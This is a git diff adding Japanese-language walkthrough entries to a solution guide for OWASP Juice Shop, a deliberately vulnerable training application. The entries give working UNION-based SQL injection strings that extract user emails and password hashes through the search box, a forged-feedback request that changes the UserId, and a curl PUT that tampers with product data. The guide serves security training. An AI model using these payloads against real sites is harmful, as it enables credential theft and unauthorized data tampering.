@@ -338,3 +338,49 @@ curl -X PUT "https://[juice shop path]/api/Products/1" -H "Content-Type: applica
 ```
 curl -X PUT "https://[juice shop path]/api/Products/1" -H "Content-Type: application/json" --data-binary '{"description":""}'
 ```
+
+### 19.User Credentials
+商品検索ボックスを使ってUsersテーブルから情報を取得できないか試してみる  
+商品検索ボックスに下記を挿入し検索  
+```
+invalid')) UNION SELECT * FROM USERS--
+```
+
+デベロッパーツール->ネットワークタブ->応答でレスポンスを確認する
+```
+Error: SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of result columns
+SELECT * FROM Products WHERE ((name LIKE '%invalid')) UNION SELECT * FROM USERS--%' OR description LIKE '%invalid')) UNION SELECT * FROM USERS--%') AND deletedAt IS NULL) ORDER BY name
+```
+
+UNIONが使えそうなのでカラム数を調節する
+```
+invalid')) UNION SELECT 1,2,3,... FROM USERS--
+```
+
+上記のように数が一致するまで増やしてみる
+
+```
+invalid')) UNION SELECT 1,2,3,4,5,6,7,8 FROM USERS--
+```
+
+上記で一致することがわかったのでUsersテーブルの情報を取得してみる
+```
+invalid')) UNION SELECT 1,id,email,password,5,6,7,8 FROM USERS--
+```
+
+これで目標達成
+
+### 20.Forged Feedback
+7.Zero Starsを応用し、ログイン状態で評価を送信しておく  
+ネットワークタブ確認し、/api/Feedbacks/を編集し再送信する  
+```
+{"UserId":1,"comment":"submit","rating":1}
+```
+
+上記のUserIdを存在するUserIdに変更して送信すると達成
+
+### 21.Payback Time
+
+
+### 22.Forgotten Developer Backup
+
